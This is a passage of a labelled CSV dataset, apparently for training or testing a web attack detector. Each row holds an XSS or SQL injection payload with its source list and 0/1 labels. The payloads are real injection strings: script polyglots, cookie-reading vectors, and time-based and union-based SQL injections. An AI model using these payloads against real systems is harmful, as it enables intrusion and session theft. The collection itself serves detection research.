+exp5_00269,"<div id=""83""><x:template xmlns:x=""http://www.wapforum.org/2001/wml""  x:ontimer=""$(x:unesc)j$(y:escape)a$(z:noecs)v$(x)a$(y)s$(z)cript$x:alert(83)""><x:timer value=""1""/></x:template>//[""'`-->]]>]</div>",0,xss,,PATT/XSS/MarioXSSVectors.txt,"<div id=""83""><x:template xmlns:x=""http://www.wapforum.org/2001/wml""  x:ontimer=""$(x:unesc)j$(y:escape)a$(z:noecs)v$(x)a$(y)s$(z)cript$x:alert(83)""><x:timer value=""1""/></x:template>//[""'`-->]]>]</div>",1
+exp5_00270,"<div id=""91"">[A]",0,xss,,PATT/XSS/MarioXSSVectors.txt,"<div id=""91"">[A]",0
+exp5_00271,<feImage>,0,xss,,PATT/XSS/MarioXSSVectors.txt,<feImage>,0
+exp5_00272,"<set attributeName=""xlink:href"" to=""data:image/svg+xml;charset=utf-8;base64,",0,xss,,PATT/XSS/MarioXSSVectors.txt,"<set attributeName=""xlink:href"" to=""data:image/svg+xml;charset=utf-8;base64,",1
+exp5_00273,"<div id=d><x xmlns=""><iframe onload=alert(97)""></div>",0,xss,,PATT/XSS/MarioXSSVectors.txt,"<div id=d><x xmlns=""><iframe onload=alert(97)""></div>",0
+exp5_00274,"<!a foo=x=`y><img alt=""`><img src=xx:x onerror=alert(2)//"">",0,xss,,PATT/XSS/MarioXSSVectors.txt,"<!a foo=x=`y><img alt=""`><img src=xx:x onerror=alert(2)//"">",1
+exp5_00275,"<a id=""x""><rect fill=""white"" width=""1000"" height=""1000""/></a>",0,xss,,PATT/XSS/MarioXSSVectors.txt,"<a id=""x""><rect fill=""white"" width=""1000"" height=""1000""/></a>",0
+exp5_00276,"<path d=""M0,0"" style=""marker-start:url(test4.svg#a)""/>",0,xss,,PATT/XSS/MarioXSSVectors.txt,"<path d=""M0,0"" style=""marker-start:url(test4.svg#a)""/>",0
+exp5_00277,</script>,0,xss,,PATT/XSS/MarioXSSVectors.txt,</script>,0
+exp5_00278,"$(""a.bar"").click(function() {",0,xss,,PATT/XSS/MarioXSSVectors.txt,"$(""a.bar"").click(function() {",1
+exp5_00279,alert('bar');,0,xss,,PATT/XSS/MarioXSSVectors.txt,alert('bar');,1
+exp5_00280,"location=""http://html5sec.org"";",0,xss,,PATT/XSS/MarioXSSVectors.txt,"location=""http://html5sec.org"";",1
+exp5_00281,id    ID    #REQUIRED>]>,0,xss,,PATT/XSS/MarioXSSVectors.txt,id    ID    #REQUIRED>]>,0
+exp5_00282,jAvascript:alert('Top Page Location: '+document.location+' Host Page Cookies: '+document.cookie);//,0,xss,,PATT/XSS/MarioXSSVectors.txt,jAvascript:alert('Top Page Location: '+document.location+' Host Page Cookies: '+document.cookie);//,1
+exp5_00283,</xmp>,0,xss,,PATT/XSS/MarioXSSVectors.txt,</xmp>,0
+exp5_00284,<eval>new ActiveXObject(&apos;htmlfile&apos;).parentWindow.alert(135)</eval>,0,xss,,PATT/XSS/MarioXSSVectors.txt,<eval>new ActiveXObject(&apos;htmlfile&apos;).parentWindow.alert(135)</eval>,1
+exp5_00285,"""onmouseover=prompt(941634)",0,xss,,PATT/XSS/XSSDetection.txt,"""onmouseover%3dprompt(941634)",0
+exp5_00286,<input type=text value=“XSS”>,0,xss,,PATT/XSS/XSSDetection.txt,<input type=text value=“XSS”>,0
+exp5_00287,A” autofocus onfocus=alert(“XSS”)//,0,xss,,PATT/XSS/XSSDetection.txt,A” autofocus onfocus=alert(“XSS”)//,0
+exp5_00288,+ADw-script+AD4-alert(+ACc-utf-7!+ACc-)+ADw-+AC8-script+AD4-,0,xss,,PATT/XSS/XSSDetection.txt,+ADw-script+AD4-alert(+ACc-utf-7!+ACc-)+ADw-+AC8-script+AD4-,0
+exp5_00290,"</b style=""expr/**/ession(alert('vulnerable'))"">",0,xss,,PATT/XSS/XSSDetection.txt,"</b style=""expr/**/ession(alert('vulnerable'))"">",0
+exp5_00291,"<STYLE>li {list-style-image: url(""javascript:alert('XSS')"");}</STYLE><UL><LI>XSS",0,xss,,PATT/XSS/XSSDetection.txt,"<STYLE>li {list-style-image: url(""javascript:alert('XSS')"");}</STYLE><UL><LI>XSS",1
+exp5_00292,<!--[if gte IE 4]>,0,xss,,PATT/XSS/XSSDetection.txt,<!--[if gte IE 4]>,0
+exp5_00293,"<EMBED SRC=""http://ha.ckers.org/xss.swf"" AllowScriptAccess=""always""></EMBED>",0,xss,,PATT/XSS/XSSDetection.txt,"<EMBED SRC=""http://ha.ckers.org/xss.swf"" AllowScriptAccess=""always""></EMBED>",0
+exp5_00294,"<XML SRC=""xsstest.xml"" ID=I></XML>",0,xss,,PATT/XSS/XSSDetection.txt,"<XML SRC=""xsstest.xml"" ID=I></XML>",0
+exp5_00295,"<?xml:namespace prefix=""t"" ns=""urn:schemas-microsoft-com:time"">",0,xss,,PATT/XSS/XSSDetection.txt,"<?xml:namespace prefix=""t"" ns=""urn:schemas-microsoft-com:time"">",0
+exp5_00296,&#000060,0,xss,,PATT/XSS/XSSDetection.txt,&#000060,1
+exp5_00297,&#60;,0,xss,,PATT/XSS/XSSDetection.txt,&#60;,1
+exp5_00298,&#X3c,0,xss,,PATT/XSS/XSSDetection.txt,&#X3c,1
+exp5_00299,&#X03c,0,xss,,PATT/XSS/XSSDetection.txt,&#X03c,1
+exp5_00300,&#X0003c,0,xss,,PATT/XSS/XSSDetection.txt,&#X0003c,1
+exp5_00301,&#X00003c,0,xss,,PATT/XSS/XSSDetection.txt,&#X00003c,1
+exp5_00302,&#x003C,0,xss,,PATT/XSS/XSSDetection.txt,&#x003C,1
+exp5_00303,&#X03C,0,xss,,PATT/XSS/XSSDetection.txt,&#X03C,1
+exp5_00304,&#X00003C;,0,xss,,PATT/XSS/XSSDetection.txt,&#X00003C;,1
+exp5_00305,<svg onload=alert(1)>,0,xss,,PATT/XSS/BRUTELOGIC-XSS-STRINGS.txt,<svg onload=alert(1)>,0
+exp5_00306,<x oncut=alert(1)>copy this!,0,xss,,PATT/XSS/BRUTELOGIC-XSS-STRINGS.txt,<x oncut=alert(1)>copy this!,0
+exp5_00307,"';alert(String.fromCharCode(88,83,83))//';alert(String.fromCharCode(88,83,83))//"";alert(String.fromCharCode(88,83,83))//"";alert(String.fromCharCode(88,83,83))//--></SCRIPT>"">'><SCRIPT>alert(String.fromCharCode(88,83,83))</SCRIPT>",0,xss,,PATT/XSS/XSS_Polyglots.txt,"';alert(String.fromCharCode(88,83,83))//';alert(String.fromCharCode(88,83,83))//"";alert(String.fromCharCode(88,83,83))//"";alert(String.fromCharCode(88,83,83))//--></SCRIPT>"">'><SCRIPT>alert(String.fromCharCode(88,83,83))</SCRIPT>",1
+exp5_00308,“ onclick=alert(1)//<button ‘ onclick=alert(1)//> */ alert(1)//,0,xss,,PATT/XSS/XSS_Polyglots.txt,“ onclick=alert(1)//<button ‘ onclick=alert(1)//> */ alert(1)//,0
+exp5_00309,"'"">><marquee><img src=x onerror=confirm(1)></marquee>""></plaintext\></|\><plaintext/onmouseover=prompt(1)><script>prompt(1)</script>@gmail.com<isindex formaction=javascript:alert(/XSS/) type=submit>'-->""></script><script>alert(1)</script>""><img/id=""confirm&lpar;1)""/alt=""/""src=""/""onerror=eval(id&#x29;>'""><img src=""http://i.imgur.com/P8mL8.jpg"">",0,xss,,PATT/XSS/XSS_Polyglots.txt,"'"">><marquee><img src=x onerror=confirm(1)></marquee>""></plaintext\></|\><plaintext/onmouseover=prompt(1)><script>prompt(1)</script>@gmail.com<isindex formaction=javascript:alert(/XSS/) type=submit>'-->""></script><script>alert(1)</script>""><img/id=""confirm&lpar;1)""/alt=""/""src=""/""onerror=eval(id&%23x29;>'""><img src=""http://i.imgur.com/P8mL8.jpg"">",1
+exp5_00310,"JavaScript://%0Aalert?.(1)//'/*\'/*""/*\""/*`/*\`/*&apos;)/*<!--></Title/</Style/</Script/</textArea/</iFrame/</noScript>\74k<K/contentEditable/autoFocus/OnFocus=/*${/*/;{/**/(alert)(1)}//><Base/Href=//X55.is\76-->",0,xss,,PATT/XSS/XSS_Polyglots.txt,"JavaScript://%250Aalert?.(1)//'/*\'/*""/*\""/*`/*\`/*%26apos;)/*<!--></Title/</Style/</Script/</textArea/</iFrame/</noScript>\74k<K/contentEditable/autoFocus/OnFocus=/*${/*/;{/**/(alert)(1)}//><Base/Href=//X55.is\76-->",1
+exp5_00311,"<script\x2Ftype=""text/javascript"">javascript:alert(1);</script>",0,xss,,PATT/XSS/xss_alert.txt,"<script\x2Ftype=""text/javascript"">javascript:alert(1);</script>",1
+exp5_00312,"<html onMouseDown html onMouseDown=""javascript:javascript:alert(1)""></html onMouseDown>",0,xss,,PATT/XSS/xss_alert.txt,"<html onMouseDown html onMouseDown=""javascript:javascript:alert(1)""></html onMouseDown>",0
+exp5_00313,"<a href=""javas\x0Ccript:javascript:alert(1)"" id=""fuzzelement1"">test</a>",0,xss,,PATT/XSS/xss_alert.txt,"<a href=""javas\x0Ccript:javascript:alert(1)"" id=""fuzzelement1"">test</a>",0
+exp5_00314,"<script>if(""x\\xE0\xB9\x92"".length==2) { javascript:alert(1);}</script>",0,xss,,PATT/XSS/xss_alert.txt,"<script>if(""x\\xE0\xB9\x92"".length==2) { javascript:alert(1);}</script>",1
+exp5_00315,"ABC<div style=""x:\xE2\x80\x84expression(javascript:alert(1)"">DEF",0,xss,,PATT/XSS/xss_alert.txt,"ABC<div style=""x:\xE2\x80\x84expression(javascript:alert(1)"">DEF",0
+exp5_00316,"ABC<div style=""x:\xEF\xBB\xBFexpression(javascript:alert(1)"">DEF",0,xss,,PATT/XSS/xss_alert.txt,"ABC<div style=""x:\xEF\xBB\xBFexpression(javascript:alert(1)"">DEF",0
+exp5_00317,"<a href=""\x11javascript:javascript:alert(1)"" id=""fuzzelement1"">test</a>",0,xss,,PATT/XSS/xss_alert.txt,"<a href=""\x11javascript:javascript:alert(1)"" id=""fuzzelement1"">test</a>",0
+exp5_00318,"<a href=""\xE2\x80\x89javascript:javascript:alert(1)"" id=""fuzzelement1"">test</a>",0,xss,,PATT/XSS/xss_alert.txt,"<a href=""\xE2\x80\x89javascript:javascript:alert(1)"" id=""fuzzelement1"">test</a>",0
+exp5_00319,"<a href=""\xE2\x80\x86javascript:javascript:alert(1)"" id=""fuzzelement1"">test</a>",0,xss,,PATT/XSS/xss_alert.txt,"<a href=""\xE2\x80\x86javascript:javascript:alert(1)"" id=""fuzzelement1"">test</a>",0
+exp5_00320,"`""'><img src=xxx:x \x2Fonerror=javascript:alert(1)>",0,xss,,PATT/XSS/xss_alert.txt,"`""'><img src=xxx:x \x2Fonerror=javascript:alert(1)>",1
+exp5_00321,"`""'><img src=xxx:x \x20onerror=javascript:alert(1)>",0,xss,,PATT/XSS/xss_alert.txt,"`""'><img src=xxx:x \x20onerror=javascript:alert(1)>",1
+exp5_00322,"""`'><script>\xE2\x80\x8Bjavascript:alert(1)</script>",0,xss,,PATT/XSS/xss_alert.txt,"""`'><script>\xE2\x80\x8Bjavascript:alert(1)</script>",1
+exp5_00323,"<![><img src=""]><img src=x onerror=javascript:alert(1)//"">",0,xss,,PATT/XSS/xss_alert.txt,"<![><img src=""]><img src=x onerror=javascript:alert(1)//"">",0
+exp5_00324,"<style><img src=""</style><img src=x onerror=javascript:alert(1)//"">",0,xss,,PATT/XSS/xss_alert.txt,"<style><img src=""</style><img src=x onerror=javascript:alert(1)//"">",0
+exp5_00325,"<script>({set/**/$($){_/**/setter=$,_=javascript:alert(1)}}).$=eval</script>",0,xss,,PATT/XSS/xss_alert.txt,"<script>({set/**/$($){_/**/setter=$,_=javascript:alert(1)}}).$=eval</script>",1
+exp5_00326,<!--[if gte IE 4]><SCRIPT>javascript:alert(1);</SCRIPT><![endif]-->,0,xss,,PATT/XSS/xss_alert.txt,<!--[if gte IE 4]><SCRIPT>javascript:alert(1);</SCRIPT><![endif]-->,1
+exp5_00327,"<META HTTP-EQUIV=""refresh"" CONTENT=""0;url=data:text/html base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K"">",0,xss,,PATT/XSS/xss_alert.txt,"<META HTTP-EQUIV=""refresh"" CONTENT=""0;url=data:text/html base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K"">",1
+exp5_00328,<img/src=`,0,xss,,PATT/XSS/xss_alert.txt,<img/src=`%00` onerror=this.onerror=confirm(1),1
+exp5_00329,<style/onload=&lt;!--&#09;&gt;&#10;alert&#10;&lpar;1&rpar;>,0,xss,,PATT/XSS/xss_alert.txt,<style/onload=&lt;!--&#09;&gt;&#10;alert&#10;&lpar;1&rpar;>,1
+exp5_00330,"/*iframe/src*/<iframe/src=""<iframe/src=@""/onload=prompt(1) /*iframe/src*/>",0,xss,,PATT/XSS/xss_alert.txt,"/*iframe/src*/<iframe/src=""<iframe/src=@""/onload=prompt(1) /*iframe/src*/>",0
+exp5_00331,1')) as hqhs where 5383=5383;select (case when (8978=1426) then 1 else 8978*(select 8978 from master..sysdatabases) end)--,0,sqli,,HTTPParams/payload_full.csv,1')) as hqhs where 5383=5383;select (case when (8978=1426) then 1 else 8978*(select 8978 from master..sysdatabases) end)--,1
+exp5_00332,"-3729')) or 5023=ctxsys.drithsx.sn(5023,(chr(113)||chr(113)||chr(112)||chr(106)||chr(113)||(select (case when (5023=5023) then 1 else 0 end) from dual)||chr(113)||chr(122)||chr(118)||chr(122)||chr(113))) and (('czed'='czed",0,sqli,,HTTPParams/payload_full.csv,"-3729')) or 5023=ctxsys.drithsx.sn(5023,(chr(113)||chr(113)||chr(112)||chr(106)||chr(113)||(select (case when (5023=5023) then 1 else 0 end) from dual)||chr(113)||chr(122)||chr(118)||chr(122)||chr(113))) and (('czed'='czed",1
+exp5_00333,"1')) as umah where 3781=3781 union all select null,null,null,null#",0,sqli,,HTTPParams/payload_full.csv,"1')) as umah where 3781=3781 union all select null,null,null,null#",0
+exp5_00334,"1') or 8466=benchmark(5000000,md5(0x694a4745)) and ('ffzv'='ffzv",0,sqli,,HTTPParams/payload_full.csv,"1') or 8466=benchmark(5000000,md5(0x694a4745)) and ('ffzv'='ffzv",0
+exp5_00335,"1%"") union all select null,null,null,null,null,null,null,null,null--",0,sqli,,HTTPParams/payload_full.csv,"1%"") union all select null,null,null,null,null,null,null,null,null--",0
+exp5_00336,"1) as tgqd where 6369=6369 and 6055=ctxsys.drithsx.sn(6055,(chr(113)||chr(113)||chr(112)||chr(106)||chr(113)||(select (case when (6055=6055) then 1 else 0 end) from dual)||chr(113)||chr(122)||chr(118)||chr(122)||chr(113)))--",0,sqli,,HTTPParams/payload_full.csv,"1) as tgqd where 6369=6369 and 6055=ctxsys.drithsx.sn(6055,(chr(113)||chr(113)||chr(112)||chr(106)||chr(113)||(select (case when (6055=6055) then 1 else 0 end) from dual)||chr(113)||chr(122)||chr(118)||chr(122)||chr(113)))--",1
+exp5_00337,"1%') and row(6237,7469)>(select count(*),concat(0x7171706a71,(select (elt(6237=6237,1))),0x717a767a71,floor(rand(0)*2))x from (select 5192 union select 3785 union select 3931 union select 7158)a group by x) and ('%'='",0,sqli,,HTTPParams/payload_full.csv,"1%') and row(6237,7469)>(select count(*),concat(0x7171706a71,(select (elt(6237=6237,1))),0x717a767a71,floor(rand(0)*2))x from (select 5192 union select 3785 union select 3931 union select 7158)a group by x) and ('%'='",0
+exp5_00338,"1);select count(*) from domain.domains as t1,domain.columns as t2,domain.tables as t3 and (3770=3770",0,sqli,,HTTPParams/payload_full.csv,"1);select count(*) from domain.domains as t1,domain.columns as t2,domain.tables as t3 and (3770=3770",1
+exp5_00339,"1' where 7080=7080 or 8514=benchmark(5000000,md5(0x544d5a4c))#",0,sqli,,HTTPParams/payload_full.csv,"1' where 7080=7080 or 8514=benchmark(5000000,md5(0x544d5a4c))#",0
+exp5_00340,1')));select (case when (6969=5797) then 6969 else 6969*(select 6969 from information_schema.character_sets) end)#,0,sqli,,HTTPParams/payload_full.csv,1')));select (case when (6969=5797) then 6969 else 6969*(select 6969 from information_schema.character_sets) end)#,1
+exp5_00341,"1');select benchmark(5000000,md5(0x4c4d6142))",0,sqli,,HTTPParams/payload_full.csv,"1');select benchmark(5000000,md5(0x4c4d6142))",1
+exp5_00342,"1'))) and 8635=(select count(*) from generate_series(1,5000000))--",0,sqli,,HTTPParams/payload_full.csv,"1'))) and 8635=(select count(*) from generate_series(1,5000000))--",0
+exp5_00343,1')) as iuta where 1482=1482;waitfor delay '0:0:5'--,0,sqli,,HTTPParams/payload_full.csv,1')) as iuta where 1482=1482;waitfor delay '0:0:5'--,1
+exp5_00344,1'));select (case when (8601=1220) then 8601 else 8601*(select 8601 from mysql.db) end)#,0,sqli,,HTTPParams/payload_full.csv,1'));select (case when (8601=1220) then 8601 else 8601*(select 8601 from mysql.db) end)#,1
+exp5_00345,"-5193 where 2175=2175 union all select 2175,2175,2175,2175,2175,2175,2175,2175,2175,2175#",0,sqli,,HTTPParams/payload_full.csv,"-5193 where 2175=2175 union all select 2175,2175,2175,2175,2175,2175,2175,2175,2175,2175#",0
+exp5_00346,"1')) and 6510=(select count(*) from sysusers as sys1,sysusers as sys2,sysusers as sys3,sysusers as sys4,sysusers as sys5,sysusers as sys6,sysusers as sys7) and (('tqpj'='tqpj",0,sqli,,HTTPParams/payload_full.csv,"1')) and 6510=(select count(*) from sysusers as sys1,sysusers as sys2,sysusers as sys3,sysusers as sys4,sysusers as sys5,sysusers as sys6,sysusers as sys7) and (('tqpj'='tqpj",0
+exp5_00347,"1%"")) union all select null,null,null,null,null,null#",0,sqli,,HTTPParams/payload_full.csv,"1%"")) union all select null,null,null,null,null,null#",0
+exp5_00348,1'||(select 'gnil' from dual where 7552=7552 rlike (select (case when (7689=7689) then 1 else 0x28 end)))||',0,sqli,,HTTPParams/payload_full.csv,1'||(select 'gnil' from dual where 7552=7552 rlike (select (case when (7689=7689) then 1 else 0x28 end)))||',1
+exp5_00349,1) where 6494=6494;if(6745=4078) select 6745 else drop function ytyt--,0,sqli,,HTTPParams/payload_full.csv,1) where 6494=6494;if(6745=4078) select 6745 else drop function ytyt--,1
+exp5_00350,1' or 6793=(select 6793 from pg_sleep(5)),0,sqli,,HTTPParams/payload_full.csv,1' or 6793=(select 6793 from pg_sleep(5)),0
+exp5_00351,"<img src=""jav ascript:document.cookie=true;"">",0,xss,,HTTPParams/payload_full.csv,"<img src=""jav ascript:document.cookie=true;"">",1
+exp5_00352,"<style type=""text/css"">body{background:url(""javascript:document.cookie=true"")}</style>",0,xss,,HTTPParams/payload_full.csv,"<style type=""text/css"">body{background:url(""javascript:document.cookie=true"")}</style>",0
+exp5_00353,"<textarea id=xss onfocus=javascript:eval(string['fromcharcode'](97,108,101,114,116,40,39,120,115,115,39,41,32)) autofocus>",0,xss,,HTTPParams/payload_full.csv,"<textarea id=xss onfocus=javascript:eval(string['fromcharcode'](97,108,101,114,116,40,39,120,115,115,39,41,32)) autofocus>",0
+exp5_00354,"-1<style type=""text/css"">body{background:url(""javascript:document.cookie=true"")}</style>",0,xss,,HTTPParams/payload_full.csv,"-1<style type=""text/css"">body{background:url(""javascript:document.cookie=true"")}</style>",0
+exp5_00355,"<div style=""background-image:52c8'a161332904a1c5248.10278.1053379'9"">",0,xss,,HTTPParams/payload_full.csv,"<div style=""background-image:52c8'a161332904a1c5248.10278.1053379'9"">",0
+exp5_00356,"<frameset><frame src=""javascript:document.cookie=true;""></frameset>",0,xss,,HTTPParams/payload_full.csv,"<frameset><frame src=""javascript:document.cookie=true;""></frameset>",1
+exp5_00357,">""</title><script>document.cookie=true;</script>",0,xss,,HTTPParams/payload_full.csv,">""</title><script>document.cookie=true;</script>",1
+exp5_00358,"'""</script><script>alert('xssya')</script>",0,xss,,HTTPParams/payload_full.csv,"'""</script><script>alert('xssya')</script>",0
+exp5_00359,"-1<br size=""&{document.cookie=true}"">",0,xss,,HTTPParams/payload_full.csv,"-1<br size=""&{document.cookie=true}"">",1
+exp5_00360,"<link rel=""stylesheet"" href=""http://vulnerability-lab.com/crosssitescripting.css"">",0,xss,,HTTPParams/payload_full.csv,"<link rel=""stylesheet"" href=""http://vulnerability-lab.com/crosssitescripting.css"">",0
+exp5_00361,<script>a=/crosssitescripting/ document.cookie=true;</script>,0,xss,,HTTPParams/payload_full.csv,<script>a=/crosssitescripting/ document.cookie=true;</script>,1
+exp5_00362,"<head><meta http-equiv=""content-type"" content=""text/html; charset=utf-7""> </head>+adw-script+ad4-document.cookie=true;+adw-/script+ad4-",0,xss,,HTTPParams/payload_full.csv,"<head><meta http-equiv=""content-type"" content=""text/html; charset=utf-7""> </head>+adw-script+ad4-document.cookie=true;+adw-/script+ad4-",1
+exp5_00363,write(1) autofocus><input autofocus>,0,xss,,HTTPParams/payload_full.csv,write(1) autofocus><input autofocus>,0
+exp5_00364,"<bgsound src=""javascript:document.cookie=true;"">",0,xss,,HTTPParams/payload_full.csv,"<bgsound src=""javascript:document.cookie=true;"">",1
+exp5_00365,"<table><td background=""javascript:alert('xss')"">""",0,xss,,HTTPParams/payload_full.csv,"<table><td background=""javascript:alert('xss')"">""",0
+exp5_00366,-1<body onload=document.cookie=true;>,0,xss,,HTTPParams/payload_full.csv,-1<body onload=document.cookie=true;>,1
+exp5_00367,"-1<table background=""javascript:document.cookie=true;"">",0,xss,,HTTPParams/payload_full.csv,"-1<table background=""javascript:document.cookie=true;"">",1
+exp5_00368,"<img style=""crosssitescripting:expr/*crosssitescripting*/ession(alert('crosssitescripting'))"">",0,xss,,HTTPParams/payload_full.csv,"<img style=""crosssitescripting:expr/*crosssitescripting*/ession(alert('crosssitescripting'))"">",0
+exp5_00369,"""x"" onerror=""alert(1)""></picture>",0,xss,,HTTPParams/payload_full.csv,"""x"" onerror=""alert(1)""></picture>",0
+exp5_00370,">""&<script>document.cookie=true;</script>",0,xss,,HTTPParams/payload_full.csv,">""&<script>document.cookie=true;</script>",1
